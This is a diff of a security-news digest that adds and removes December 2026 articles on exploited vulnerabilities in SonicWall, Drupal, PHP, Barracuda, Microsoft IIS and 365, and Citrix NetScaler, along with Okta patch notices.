 ### [SonicWall SMA 1000 Critical Flaw. Patch 12.4.3-04052](https://news.google.com/rss/articles/CBMimgFBVV95cUxOQXluY19uSUhXVjNweUdpZE5SUV91MEwxYUhQWGp4QnE5Z2g4RllzeDF4NFdBLURGZ0htb3ByQk9VcE1NMThSUEhVZFZndjk4MFFROFZNWGowQVp0ZVhjbTdyTmljekpCQVdBV2djVFkxV1NycnNnMmxGVEtsNXZmbVNsMVlTWElyT01hUmV4ZzllX0wyT0ZZNU9B?oc=5)
 2026-12-18 · Google News: SonicWall · SonicWall
@@ -1717,80 +2229,6 @@ Canada's Centre for Cyber Security urged administrators to apply the updates in 
 
 None of the three highest-scored flaws appeared in CISA's Known Exploited Vulnerabilities catalog as of Friday, and a check the firm ran on Thursday found no exploit code, no exploitation reports, and no KEV entries for any of the 39.
 
-### [Second Anthropic-Found Drupal Flaw Comes Under Attack](https://www.securityweek.com/second-anthropic-found-drupal-flaw-comes-under-attack/)
-2026-12-18 · SecurityWeek · Anthropic
-Evidence: press · 2 sources · full text
-
-> The vulnerability, tracked as CVE-2026-154269, appears to have been exploited as a zero-day, with Drupal reporting in-the-wild exploitation the same day it released patches
-
-Drupal is warning users that another vulnerability discovered by Anthropic’s OSS Scanner is being exploited in the wild.
-
-The vulnerability, tracked as CVE-2026-154269, appears to have been exploited as a zero-day, with Drupal reporting in-the-wild exploitation the same day it released patches.
-
-Fixes have been released for Drupal 11 and 12. Drupal 10 has reached end of life and no longer receives security fixes, but developers are making an exception for CVE-2026-154269 and have released a patched version (10.6.24).
-
-The vulnerability affects Drupal’s JSON:API module, which enables applications to access website data through web services.
-
-Due to inadequate authorization checks, an unauthenticated attacker can retrieve information that should not be publicly accessible. Websites that do not have the module installed are not affected.
-
-“Drupal Steward blocks some but not all known attack vectors for this vulnerability. Sites should still plan to upgrade immediately since sensitive data may be exposed even for sites with Drupal Steward,” developers noted.
-
-Advertisement. Scroll to continue reading.
-
-Drupal has not disclosed the scale of the attacks or who is behind them.
-
-Anthropic’s OSS Scanner, which provides recurring AI-powered security assessments for participating open source projects at no cost, has been credited with identifying three underlying weaknesses.
-
-The cybersecurity agency CISA added CVE-2026-154269 to its KEV catalog on Thursday, instructing federal agencies to address it by December 20.
-
-News of CVE-2026-154269’s exploitation comes just weeks after Drupal site owners and administrators were warned about attacks targeting a flaw tracked as CVE-2026-132165 and dubbed Fail2Install, which was also discovered by Anthropic’s OSS Scanner.
-
-CVE-2026-154269 is at least the fourth Drupal core vulnerability exploited in 2026, or the fifth if a Commerce Core module vulnerability is included.
-
-### [PHP Fixes 15 Security Flaws, Including Bugs Dating Back More Than 20 Years](https://securityaffairs.com/205863/security/php-fixes-15-security-flaws-including-bugs-dating-back-more-than-20-years.html)
-2026-12-18 · Security Affairs
-Evidence: press · single source · full text
-
-> The development team has fixed 15 vulnerabilities across all supported PHP versions, including five rated critical
-
-PHP fixes 15 security flaws, including five critical bugs, two of which have remained undetected for over 20 years.
-
-The latest PHP security release highlights how old code can remain a security liability for years. The development team has fixed 15 vulnerabilities across all supported PHP versions, including five rated critical. Some of the flaws affect code introduced more than 20 years ago, while others expose weaknesses in functions developers rely on to prevent command and SQL injection attacks.
-
-Two of the most concerning vulnerabilities affect PHP installations running as an Apache module (mod_php). They date back to 2003 and 2005 and could allow unauthenticated attackers to crash Apache worker processes. Researchers have also demonstrated command execution through both flaws, although exploitation depends on the server configuration.
-
-The first flaw, tracked as CVE-2026-151113, involves memory management when Apache starts a second PHP request while another request is still running. This can cause PHP to free memory that the original request continues to use. The project’s security advisory describes a demonstrated attack involving a malformed upload request and an error page processed by PHP. The researchers consider a complete remote exploit feasible, although bypassing memory address randomization remains a challenge.
-
-“PHP running as an Apache module can start and shut down a second PHP request while an earlier request is still active. The nested shutdown frees memory and request state that the first request continues to use. An unauthenticated attacker who can trigger this reentry can cause denial of service and potentially execute arbitrary code with the worker’s privileges.” reads the advisory. “The demonstrated command-execution path uses a malformed multipart request and a local PHP-backed ErrorDocument 400. This issue affects the apache2handler SAPI, commonly called mod_php. PHP-FPM and PHP-CGI do not use the affected in-process Apache request lifecycle.”
-
-The second issue, CVE-2026-150630, can corrupt memory when a script invoked through virtual() or server-side includes is interrupted during execution. Tests demonstrated that an attacker could potentially execute commands with the privileges of the Apache worker, even with standard memory protections enabled. The vulnerable code dates back to a 2003 release.
-
-Both vulnerabilities affect mod_php deployments. PHP-FPM and PHP-CGI do not use the affected Apache request-handling mechanisms.
-
-Another important finding concerns PHP’s security functions. Developers use escaping functions to prevent untrusted input from being interpreted as operating system commands or SQL statements. However, two newly disclosed vulnerabilities show that these protections can fail when applications use particular legacy character encodings.
-
-CVE-2026-128988 affects shell escaping functions. Under certain multibyte character sets, including GBK, Big5 and Shift_JIS, attackers can hide command characters inside encoded input and bypass escaping protections. Applications that pass user-controlled data to affected functions, including escapeshellcmd() and the additional-parameters argument of mail(), may allow attackers to execute commands with the privileges of the PHP process.
-
-The vulnerable code has been present since 2008.
-
-CVE-2026-151070, the highest-rated vulnerability in this release, carries a CVSS 4.0 score of 9.3. It affects SQL escaping when applications use the gb18030 character set. Specially crafted input can bypass escaping performed by mysqli_real_escape_string(), PDO::quote(), and PDO_MySQL’s default emulated prepared statements, allowing an attacker to alter SQL queries.
-
-The vulnerability does not affect utf8mb4 connections or server-side prepared statements. It has existed since 2014 and was discovered through code inspection rather than an observed attack.
-
-The fifth critical vulnerability, CVE-2026-150691, affects OPcache’s JIT compilation process. If a PHP process is terminated during compilation, incomplete cleanup can leave invalid memory references in shared memory. Other workers may then crash when they access those references, potentially making the application unavailable until PHP restarts. The JIT feature is disabled by default, and the advisory does not demonstrate remote code execution through this issue.
-
-The remaining vulnerabilities include resource exhaustion flaws that can consume disk space, exhaust memory or CPU resources, and hang PHP worker threads. The release also fixes a cross-site scripting issue affecting the sample status page distributed with PHP-FPM. Administrators who copied that page into their own document roots must update it separately.
-
-PHP has released fixes in versions 8.2.37, 8.3.38, 8.4.29, 8.5.14, and 8.6.1. The development team stressed that the critical vulnerabilities generally require non-default configurations or uncommon deployment conditions. Its advisories do not report attacks exploiting these issues.
-
-Administrators should upgrade to the latest PHP releases and apply temporary mitigations if immediate patching is not possible. These include using static Apache error pages, avoiding affected request-handling patterns, switching to UTF-8 locales, and using utf8mb4 or server-side prepared statements. PHP 8.2 will stop receiving security updates on December 31, 2026, requiring users to plan a migration. This is the third consecutive month with critical PHP fixes, highlighting the risks of legacy code and unsupported software.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, CVE-2026-151113)
-
 ### [SonicWall SMA 1000 flaw CVE-2026-152654 scores 9.8, attacks suspected](https://news.google.com/rss/articles/CBMiowFBVV95cUxPOFNjcVltLXFmdE1qY3pWU3NhNlMyZ1duQjhXR0FxVXl6cDhpdjBLTzBxemM4Y1pENmZLWXc5THc2OU1HSm1sbnVYekI4RnFZdUdDZmY5RmxlQjlIMHJYZmRBOEdWY0FWQjhVNTZfVFBJeFlUYUl2RVhscUhHNk1xYzlVSWtXcTRKdDg1XzlaalFyem9ZN2FnZXdOaDk1MlR3eDBr?oc=5)
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · 3 sources · no text
@@ -1799,11 +2237,11 @@ Evidence: aggregator · 3 sources · no text
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
 
-### [Critical SonicWall SMA 1000 Series vulnerability being exploited](https://news.google.com/rss/articles/CBMihAFBVV95cUxQbXBxTmxKVFpzZjlvNXpSQ2lLdGhJMGEtOUhYYkhvRFIxWWdiWklkekU0NF9UTHhrSHNjY3FDdkRmWlVpNlNzdFRGZ3IzN2w1akRkRUlqYUgzbDIxR1Z0UDFUUFdidDF1eWxadEloRUhLNElxUnVDZDJUMHc3ZU15RG9jTU8?oc=5)
+### [CVE-2026-152654: SonicWall SMA 1000 Authentication Bypass Prompts Patch and Access Warnings](https://news.google.com/rss/articles/CBMixwFBVV95cUxQTGtvYkp2WTBOa2UtakR2SS1pVkhDb0hyOVFMSzJkODZVWm5oMmlDVzZTMUdreGxHMTlLenZSNzliVHFsaElfQnBGb214ZjFYbDFuVHNnWXdWYWV0NXNHTVZ3aVlDRlpEYURVeTdzSVNoTWV2VHF5Y2ljMzJGT2kyR2psVS03YXMzOGdmWTJwQV8xdzRJaWJtbXJTWkxkLVJOSU1fYkNrUUtjYW1BUXNFTlIweWxJeXAyQ0VFQ1g5NzZfSk1vN3hJ?oc=5)
 2026-12-18 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
+Evidence: aggregator · 3 sources · no text
 
-### [SonicWall CVE-2026-152654, 9.8 Flaw in SMA 1000 Appliances](https://news.google.com/rss/articles/CBMipgFBVV95cUxNcmgyM2hFcUNna0lGNnp5TzJSMnNUOThRVnNsMEZIZDFuMlB5b2VqalAxd1Q1Xy1lUWdMUFdkb1RVa3VIQ0lGNHRnZkhEb3piWGhKQ1MtSlNZV0Ytck5LYU52ZXJJRUF3a2x4M1dVZVNUZEFkNTFoX3B1ckZJS2ZHNl9rQkJZc0d1aGFFbnpwNjd0bTNxNzF4Ym1mY1kwbktId0VoUlRR?oc=5)
+### [SonicWall SMA 1000 CVE-2026-152654, 9.8 flaw with possible active exploitation](https://news.google.com/rss/articles/CBMipgFBVV95cUxNcmgyM2hFcUNna0lGNnp5TzJSMnNUOThRVnNsMEZIZDFuMlB5b2VqalAxd1Q1Xy1lUWdMUFdkb1RVa3VIQ0lGNHRnZkhEb3piWGhKQ1MtSlNZV0Ytck5LYU52ZXJJRUF3a2x4M1dVZVNUZEFkNTFoX3B1ckZJS2ZHNl9rQkJZc0d1aGFFbnpwNjd0bTNxNzF4Ym1mY1kwbktId0VoUlRR?oc=5)
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · 3 sources · no text
 
@@ -1867,39 +2305,13 @@ CISA warns of critical VMware vCenter Server flaw exploited in attacks
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · single source · no text
 
-### [Barracuda Warns of Third Exploited ESG Vulnerability Since November](https://www.securityweek.com/barracuda-warns-of-third-exploited-esg-vulnerability-since-november/)
-2026-12-18 · SecurityWeek · Barracuda
-Evidence: press · single source · full text
-
-> Barracuda on Wednesday disclosed a critical vulnerability that threat actors have exploited to compromise its Email Security Gateway (ESG) appliances
-
-Barracuda on Wednesday disclosed a critical vulnerability that threat actors have exploited to compromise its Email Security Gateway (ESG) appliances.
-
-The flaw, tracked as CVE-2026-151754 with a CVSS score of 9.2, is described as a command injection issue that can be exploited remotely without authentication.
-
-According to an advisory published by Mandiant this week, the vulnerability stems from how the ESG web interface processes email metadata stored in logs. Exploitation of CVE-2026-151754 requires network access to the web interface.
-
-Barracuda’s investigation found that hackers obtained root privileges on a limited number of appliances, deleted log entries, and planted files to maintain access.
-
-The company has not disclosed when the attacks began, who is behind the attacks, or whether any information was stolen.
-
-The vulnerability appears to have been exploited as a zero-day. According to Mandiant, Barracuda confirmed the flaw on December 11 and released a fix five days later.
-
-Advertisement. Scroll to continue reading.
-
-The patch has been distributed to appliances configured to receive security updates automatically. Customers running firmware versions 9.1.x and older need to upgrade to a newer version to receive patches.
-
-Barracuda cautioned that installing the patch doesn’t reverse the modifications attackers made. The company is reaching out to customers whose devices may have been breached.
-
-Shortly after Barracuda disclosed the vulnerability, Censys reported identifying roughly 3,400 ESG appliances with internet-accessible mail services, with the United States accounting for the largest population, followed by China and Germany. The number of devices that are actually vulnerable is unknown.
-
-CISA added CVE-2026-151754 to its KEV catalog on Thursday, setting a December 20 remediation deadline for federal agencies and requiring forensic triage.
-
-The exploitation of two other Barracuda ESG flaws, CVE-2026-116606 and CVE-2026-111560, came to light in November. Barracuda pointed out that the patches released for the November vulnerabilities do not address the latest flaw.
-
 ### [SonicWall Fixes SMA 1000 Flaw After Suspected Attacks](https://news.google.com/rss/articles/CBMiiwFBVV95cUxNREZWQk5RSzRiUjJFVi1lYWVwLXR2SURYNjZTeHdHNmFnZXVwNGlNQnVsQ21fbnBRakNsd01BWGtzenFMSVhfLVJjbEVRUlJPSmFKYm5zWnJyYmVGejBJUGRORlFqa095aFRJYUZnOFlqazkybWI3N1dsbzc5ZUNCX1U0OE42U1JTbHVJ0gGQAUFVX3lxTE83Y0hXSHJnWU1Zd3lBYklRekFBNGlBVzY5Z2lwOGpvX2VZLTRfTE1LRTJrLTRqNklBVWtjdDF2eVZsNk1CNUlKQkNlY1B0UEljNGM1SnVpYnpuTFpnR0NwbE0wSFdOMnFVcFY0SnVGaE9UWVV3bzRheUVwMll3dHlDWmt0NUF2c19Gd1NQYTRJTQ?oc=5)
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · 3 sources · no text
+
+### [Critical SonicWall Authentication Bypass Vulnerability Actively Exploited in Attacks](https://news.google.com/rss/articles/CBMijwFBVV95cUxOTE1sY2tybXdDb2JwZ3M3NkF0N250dDNzOUdqcmR0U3hqZFZYZTZDNEtRUnFMZm9fNzEyanRIN0tzdnRmOUw4QXFiZUZ1VWhmQjMtOEtTTWVLQmZOTnFUZF9RY1hlZ3A5bUsxNUpHeUV5ZFkxRkVXVTAzN01KczhkR09OZVY1S3ZyR1FhRF84a9IBlAFBVV95cUxNX1RwMHkyekpTdGJONTFlU3YwaEVlYWFESS1ZaFl5S2E2cUZ1RmVpQ0VDYW9IbF9lMjRJZU1scUpDMWRqb20tTHo2THVKeHVVaUxLUkJjY0pQMTVVQ1VBaUU4Zmh2SWFqbnY4VkRlY2NwMVUzeXRJNXNmdHl0Z1cydEkxOUFhUlFMcDVYbkhmcEFwTlIt?oc=5)
+2026-12-18 · Google News: SonicWall · SonicWall
+Evidence: aggregator · 35 sources · no text
 
 ### [Attackers will know more about your software’s flaws than you do in 2027](https://www.csoonline.com/article/4262605/attackers-will-know-more-about-your-softwares-flaws-than-you-do-in-2027.html)
 2026-12-18 · CSO Online
@@ -7649,6 +8061,30 @@ Evidence: aggregator · aggregator only · no text
 2026-12-17 · Google News: Trellix · Trellix
 Evidence: aggregator · 3 sources · no text
 
+### [Linux Kernel (“Dirty Wrap”) Security Update CVE-2026-145930](https://sec.okta.com/articles/2026/12/linux-kernel-dirty%20wrap-security-update-cve-2026-145930/)
+2026-12-17 · Okta Blog · Okta
+Evidence: first-party · 2 sources · full text
+
+> 9) addressing a local privilege escalation flaw in the kernel’s TLS (kTLS) module that allows an unprivileged local user to overwrite the page cache of read-only files and gain...
+
+What happened?
+
+On December 16, 2026, the Linux kernel project published CVE-2026-145930 (coined “Dirty Wrap”), alongside stable kernel security updates (Linux 6.1.195, 6.6.165, 6.12.122, 6.18.68, and 7.3.9) addressing a local privilege escalation flaw in the kernel’s TLS (kTLS) module that allows an unprivileged local user to overwrite the page cache of read-only files and gain root access.
+
+Okta’s response
+
+Cloud services: Okta’s cloud services are not affected. The change is continuing to roll out across Auth0 production.
+
+On-premise software: Remediation in progress. Okta Access Gateway, our on-premise product, requires a patch. We are working through remediation measures.
+
+We will continue to provide updates as available.
+
+Resources
+
+Linux Kernel CVE Announcement
+
+Last Update: December 17, 2026 10:30am PT
+
 ### [Node.js 26.x Security Update (CVE-2026-143945)](https://sec.okta.com/articles/2026/12/nodejs-26-x-security-update-cve-2026-143945/)
 2026-12-17 · Okta Blog · Okta
 Evidence: first-party · 4 sources · full text
@@ -7688,30 +8124,6 @@ We will continue to provide updates as available.
 Resources
 
 PHP 8.2.37, 8.3.38, 8.4.29, 8.5.14, and 8.6.1 Released
-
-Last Update: December 17, 2026 10:30am PT
-
-### [Linux Kernel (“Dirty Wrap”) Security Update CVE-2026-145930](https://sec.okta.com/articles/2026/12/linux-kernel-dirty%20wrap-security-update-cve-2026-145930/)
-2026-12-17 · Okta Blog · Okta
-Evidence: first-party · 2 sources · full text
-
-> 9) addressing a local privilege escalation flaw in the kernel’s TLS (kTLS) module that allows an unprivileged local user to overwrite the page cache of read-only files and gain...
-
-What happened?
-
-On December 16, 2026, the Linux kernel project published CVE-2026-145930 (coined “Dirty Wrap”), alongside stable kernel security updates (Linux 6.1.195, 6.6.165, 6.12.122, 6.18.68, and 7.3.9) addressing a local privilege escalation flaw in the kernel’s TLS (kTLS) module that allows an unprivileged local user to overwrite the page cache of read-only files and gain root access.
-
-Okta’s response
-
-Cloud services: Okta’s cloud services are not affected. The change is continuing to roll out across Auth0 production.
-
-On-premise software: Remediation in progress. Okta Access Gateway, our on-premise product, requires a patch. We are working through remediation measures.
-
-We will continue to provide updates as available.
-
-Resources
-
-Linux Kernel CVE Announcement
 
 Last Update: December 17, 2026 10:30am PT
 
@@ -10309,112 +10721,6 @@ Evidence: press · single source · full text
 
 Attackers exploiting NemesIIS, the critical code-injection vulnerability in Microsoft's .NET Framework, are using a worm named NemesIIS Autohunt to automate victim discovery and infection, according to ESET researchers. “The worm is designed to discover, exploit, and report internet-facing Microsoft IIS / ASP.NET web servers,” the endpoint security shop warned in a series of posts on X. The worm delivers a downloader designed to fetch and execute additional malware, according to ESET principal malware researcher Anton Cherepanov. “Attackers may deliver different payloads to different victims,” Cherepanov told The Register. “In some cases, we observed the attackers behind this worm deploying a Monero cryptocurrency miner,” he said. “However, this does not mean it is the only payload they can deliver to compromised systems.” ESET has observed “a few dozen” instances of the worm, in addition to 91 web shells deployed across 48 vulnerable servers. The worm campaign “is likely more widespread, as our visibility is limited to systems running ESET security software,” Cherepanov said. NemesIIS Autohunt appears to have been written by a Chinese-speaking author, as all progress and status messages are in Simplified Chinese. The malware allows the attacker to specify victims, or it can automate that piece, too. For auto-targeting, the worm randomly selects countries but has a roughly 70 percent probability of choosing from a preferred list of 34. These include the US, UK, China, Russia, France, Germany, the Netherlands, Canada, Australia, and Japan. The full list, however, includes 108 countries and territories. “The worm then downloads the selected country's IP zone list from the legitimate www.ipdeny[.]com service, randomly selects a /16 block, and exhaustively scans it on ports 80 and 443 using 512 concurrent threads,” the researchers said on X. It then identifies servers running IIS with ASP.NET and attempts to exploit those vulnerable to NemesIIS. ESET also published a list of indicators of compromise, so check those out to assist in worm hunts. Meet your NemesIIS Microsoft disclosed and patched NemesIIS (CVE-2026-142748) during last week’s Patch Tuesday event, and, within hours of disclosure, the bug was under widespread exploitation, with attackers abusing the vulnerability to deploy web shells, execute commands, steal credentials, and drop other malware including Cobalt Strike. ThreatLocker CEO Danny Jenkins, in an earlier interview with The Register, called NemesIIS “one of the most dangerous vulnerabilities I’ve seen in my career.” “I was on the phone with the FBI on Wednesday and they said 3 million businesses are currently vulnerable,” Jenkins said. “We saw exploit attempts within three minutes of the announcement, and have seen at least 100 attempted cases. I expect we will see those for some time.” Over the weekend, ransomware crews joined in, abusing the flaw to infect systems with data-locking malware. Additionally, at least three separate security firms found exposed attack servers that indicate Chinese-speaking attackers exploited the CVE to plant web shells on upwards of 90 US government servers belonging to organizations including NASA, the US Department of Energy, national laboratories, and national security facilities. Researchers also said that their analysis indicates that attackers are using ARTEX or another agentic AI framework to exploit NemesIIS. ®
 
-### [Hackers turn NemesIIS exploit into ransomware attack in 57 seconds](https://www.csoonline.com/article/4261231/hackers-turn-nemesiis-exploit-into-ransomware-attack-in-57-seconds.html)
-2026-12-15 · CSO Online
-Evidence: press · single source · full text
-
-> Researchers from ThreatDown observed threat actors exploiting the recently patched Microsoft IIS web server vulnerability to deploy Weaxor ransomware and begin encrypting files...
-
-Organizations have traditionally had some breathing room between detecting an intrusion and threat actors turning it into a full-blown attack. But that window just shrank to under a minute, as a newly documented NemesIIS attack saw hackers go from initial exploitation to ransomware execution in just 57 seconds.
-
-Researchers from ThreatDown observed threat actors exploiting the recently patched Microsoft IIS web server vulnerability to deploy Weaxor ransomware and begin encrypting files within a minute of gaining access to a vulnerable Windows server.
-
-“Going from initial exploitation to ransomware execution in just 57 seconds is a stark reminder that our traditional approach to cybersecurity is no longer sufficient,” said Louis Eichenbaum, federal CTO at ColorTokens. “With the emergence of ARTEX and other agentic offensive frameworks (AOFs), and undoubtedly more to come, the speed and scale of cyberattacks will only increase.”
-
-The findings add a troubling new dimension to the growing exploitation of CVE-2026-142748. Microsoft addressed the critical remote code execution vulnerability in its December 8 security updates, but mass exploitation of internet-facing Windows servers reportedly began less than 24 hours later.
-
-ThreatDown researchers Paolo Bacchiocchi and Alessandro Urso said they caught the attack using the company’s Endpoint Detection and Response (EDR) platform, which tracked the attackers moving from an unauthenticated web request to ransomware deployment, file encryption, and attempted anti-forensic activity.
-
-Weaxor encrypted 441 files in seconds
-
-ThreatDown’s EDR telemetry recorded the first inbound connection at 8:38 a.m. on December 10, originating from an external IP address (103[.]96[.]1[.]40) that had already been flagged as exploiting NemesIIS.
-
-The compromised IIS worker process, w3wp.exe, subsequently spawned multiple instances of the Visual Basic compiler vbc.exe and the resource converter cvtres.exe, all running with SYSTEM privileges. The researchers found that the attackers had abused the ASP.NET compilation pipeline to inject and execute malicious VB.NET code.
-
-The attackers used an in-memory .NET loader, compiled inside IIS’ temporary ASP.NET cache instead of using a conventional web shell. This allowed the loader to retrieve additional .NET assemblies through subsequent HTTP requests and execute them directly in memory, reducing malicious files on disk.
-
-Fifty-seven seconds after the initial inbound connection, ThreatDown’s EDR flagged critical ransomware activity. The compromised IIS process had spawned a normal-looking notepad.exe process, which subsequently launched a malicious executable named svchost.eJqZs.exe from the Windows System32 directory.
-
-The executable, posing as a legitimate Windows service process and running with SYSTEM privileges, was identified by the researchers as belonging to the Weaxor ransomware family. The ransomware encrypted files, appending the .ROX extension to them. The EDR recorded 232 such files on initial detection, going up to 441 in the next 11 seconds.
-
-Clearing Windows Event Logs was also attempted, but ThreatDown succeeded at containment thanks to its behavioral detection and process lineage tracking capabilities, the researchers said.
-
-Additional ransomware attacks reported
-
-ThreatDown’s findings are not an isolated observation of ransomware actors exploiting NemesIIS. In an independent investigation, Sophos found the flaw being used in attacks involving both Weaxor and another ransomware strain that appends the .sorry extension to encrypted files.
-
-Sophos said its managed detection and response (MDR) team investigated NemesIIS related activity on more than 1600 IIS servers belonging to over 1200 customers between December 8 and December 13. The volume of detections surged on December 10, when the company recorded more than 600 customer cases in a single day, compared with fewer than 10 per day before the vulnerability’s disclosure.
-
-In one incident involving a software company, attackers exploited at least six IIS servers before eventually deploying Weaxor ransomware. However, unlike in the ThreatDown incident, in this case the progression from initial exploitation to ransomware execution took approximately 22 hours. Sophos also documented a separate incident at a retailer involving an unidentified ransomware strain that encrypted files with the .sorry extension.
-
-Mayuresh Dani, security research manager at Qualys Threat Research Unit, said the vulnerability’s unauthenticated nature and the speed of exploitation leave organizations with little room for manual intervention. “Patching just closes the door, but it does not kick out threat actors that are already inside,” he warned.
-
-Dani urged organizations to install Microsoft’s December 8 updates, restrict internet access to unpatched IIS servers, rotate exposed ASP.NET machine keys and credentials, and investigate potentially compromised systems.
-
-Beyond ransomware attacks, NemesIIS has also been exploited to compromise dozens of US government servers, with researchers linking the intrusions to the AI-assisted offensive framework ARTEX.
-
-### [Microsoft 365 flaw let phishers impersonate over 100 brands with authenticated emails](https://www.csoonline.com/article/4260932/microsoft-365-flaw-let-phishers-impersonate-over-100-brands-with-authenticated-emails.html)
-2026-12-15 · CSO Online
-Evidence: press · single source · full text
-
-> The attack exploited the way Exchange Online Protection handled messages arriving through certain inbound connector configurations
-
-A flaw in Microsoft 365 allowed attackers to impersonate more than 100 companies in phishing emails that passed authentication checks, even when the companies had properly configured their defenses against domain spoofing, according to the cybersecurity firm Guardio.
-
-The campaign, which Guardio named SoftSeal, began in October and impersonated companies including GitHub, Cisco, and Accenture. Researchers detected more than 50,000 fraudulent messages through their own monitoring and estimated that the campaign reached more than 10 million users worldwide.
-
-Guardio reported the vulnerability to Microsoft on November 9, who deployed an emergency fix on December 6, a day after confirming the issue. Guardio said it observed no further campaign activity from that date.
-
-The attack exploited the way Exchange Online Protection handled messages arriving through certain inbound connector configurations. It abused Enhanced Filtering for Connectors, a feature intended to help Microsoft identify the original source of messages routed through intermediary servers.
-
-Operating from their own Microsoft 365 tenant, the attackers manipulated the authentication process using falsified sender information. Because the impersonated domains authorized Microsoft’s outbound mail infrastructure in their SPF records, the messages could pass Sender Policy Framework (SPF) and Domain-based Message Authentication, Reporting and Conformance (DMARC) checks at receiving mail services such as Gmail.
-
-Once a forged sender IP address passed reputation checks, Microsoft then applied a valid Authenticated Received Chain (ARC) seal to the spoofed authentication results. Receiving mail systems would verify Microsoft’s signature without detecting the manipulation behind its authentication result.
-
-Guardio estimated that roughly one in six of the world’s 10,000 highest-ranked domains was potentially exposed based on their SPF configurations.
-
-In a December 10 advisory, Microsoft said it had deployed a global fix to prevent fraudulent messages matching the attack pattern from passing authentication checks. It also acted against the malicious tenants involved and said it had found no evidence that attackers had accessed customer tenants, mailboxes, or data.
-
-The company said that customers do not need to alter their Enhanced Filtering for Connectors settings to receive protection against SoftSeal.
-
-“This was a failure of trust between components, rather than a break in SPF or DMARC themselves,” said Sakshi Grover, research director for IDC Asia/Pacific cybersecurity services.
-
-But, added Lalit Rawat, CISO at Kanerika, a key question now is if similar flaws exist elsewhere. “I would ask each provider whether a customer can send as a domain it hasn’t verified, and whose reputation that mail would carry,” he said.
-
-Where to look for evidence
-
-Investigating SoftSeal requires distinguishing between the misuse of a company’s domain and attacks directed at its employees.
-
-Grover pointed out that the spoofed messages came from attacker-controlled tenants, so they would not appear in the brand owner’s sent-mail logs.
-
-She recommended reviewing DMARC aggregate reports dating back to October for unusual sending patterns associated with Microsoft’s outbound infrastructure. Copies of suspicious messages reported by customers or business partners could provide further evidence.
-
-Aggregate reports, however, cannot establish who received individual fraudulent messages. Security teams investigating possible attacks on their employees should search previously delivered emails purporting to come from trusted brands or suppliers, including messages that passed authentication checks.
-
-But, Grover said, email records alone may not establish whether an attack succeeded. Security teams should correlate clicks on suspicious links with subsequent sign-ins and multifactor authentication activity.
-
-However, Rawat noted, Exchange Online only retains message trace data for 90 days by default. Records from early October could therefore start disappearing by the end of December. He advised enterprises to export those records now and preserve the headers of suspicious messages.
-
-Keith Prabhu, CEO of Confidis, also pointed out that among the indicators worth looking for in preserved email headers are discrepancies between the H and CIP fields in Microsoft’s antispam reports. Guardio identified such discrepancies in the campaign.
-
-But, he added, “a clean search is not proof of safety if the logs have expired, were never retained, or headers were stripped.”
-
-When SPF and DMARC aren’t enough
-
-Microsoft continues to recommend signing outbound messages using DomainKeys Identified Mail (DKIM) and adopting stricter DMARC policies once legitimate sending sources have been properly configured.
-
-However, a stricter DMARC policy would not have made a difference in this case because the forged messages already satisfied its authentication requirements.
-
-Grover said that native cloud email controls “remain a sound baseline, but an authentication verdict cannot be the final decision about whether a message is safe.”
-
-A message’s content and unusual sender behavior may reveal signs of phishing that authentication checks miss. Enterprises can look for these signals using native cloud security capabilities or supplementary tools, she said.
-
-Prabhu also advised enterprises to scrutinize exceptions in mail-flow rules and connector configurations that establish trust between systems. Independent security telemetry could also reduce reliance on the platform’s own security assessments.
-
-Even after a phishing email reaches an employee, identity controls can limit the damage. Grover said phishing-resistant multifactor authentication should be a priority, alongside the ability to quickly revoke compromised sessions. And users should verify email requests to, for example, change payment details, outside the email conversation.
-
-Rawat added, “I’d ask any security team whether something in their stack would flag a message that passes SPF and DMARC but comes from a tenant with no link to the brand it names. If nothing would, they’re relying on the user to catch it.”
-
 ### [Self-Spreading NemesIIS Worm Targeting Vulnerable Servers](https://www.darkreading.com/vulnerabilities-threats/self-spreading-nemesiis-worm-vulnerable-servers)
 2026-12-15 · Dark Reading
 Evidence: press · single source · no text
@@ -12210,38 +12516,6 @@ x
 -- Johannes B. Ullrich, Ph.D. , Dean of Research, SANS.edu Twitter|
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
-
-### [Suspected AI Agent Exploits Critical Citrix NetScaler Flaw, Steals Configs in Six-Hour Attack](https://thehackernews.com/2026/12/suspected-ai-agent-exploits-critical.html)
-2026-12-15 · The Hacker News
-Evidence: press · single source · full text
-
-> An agentic threat actor is exploiting a newly patched critical security flaw impacting Citrix NetScaler Service Virtual Machine (SVM), according to Defused Cyber
-
-An agentic threat actor is exploiting a newly patched critical security flaw impacting Citrix NetScaler Service Virtual Machine (SVM), according to Defused Cyber.
-
-The vulnerability in question is CVE-2026-141110 (CVSS score: 9.4), which allows an unauthenticated attacker to bypass authentication controls and access restricted resources on the appliance.
-
-Successful exploitation of the flaw hinges on an attacker having access to the Citrix NetScaler SVM Management interface.
-
-It was patched by Citrix in the following versions last week in the following versions -
-
-Citrix NetScaler ADC and Citrix NetScaler Gateway 14.1-73.64 and later releases of 14.1
-
-Citrix NetScaler ADC and Citrix NetScaler Gateway 13.1-64.43 and later releases of 13.1
-
-Citrix NetScaler ADC 14.1-FIPS 14.1-73.64 FIPS and later releases of 14.1-FIPS
-
-Citrix NetScaler ADC 13.1-FIPS and 13.1-NDcPP 13.1-37.296 and later releases of 13.1-FIPS and 13.1-NDcPP
-
-Citrix NetScaler SVM 14.1-73.64 and later releases of 14.1
-
-Citrix NetScaler SVM 13.1-64.43 and later releases of 13.1
-
-In an X post shared today, Defused Cyber said it detected an artificial intelligence (AI) or agentic threat actor exploiting CVE-2026-141110 from rotating IP addresses.
-
-"A single AI pentest agent, rotating across three IPs ran the public CVE-2026-141110 PoC, then spent six hours on recon, config theft, egress tests, bind shells, and tampering," Defused Cyber added.
-
-In light of the exploitation activity, organizations are recommended to apply the fixes as soon as possible, restrict access to the SVM management interface, and ensure it's not exposed to untrusted networks.
 
 ### [Update your iPhone to fix flaw that could expose passwords as you type](https://www.malwarebytes.com/blog/bugs/2026/12/apple-fixes-flaw-that-could-expose-passwords-as-you-type)
 2026-12-15 · Malwarebytes Labs
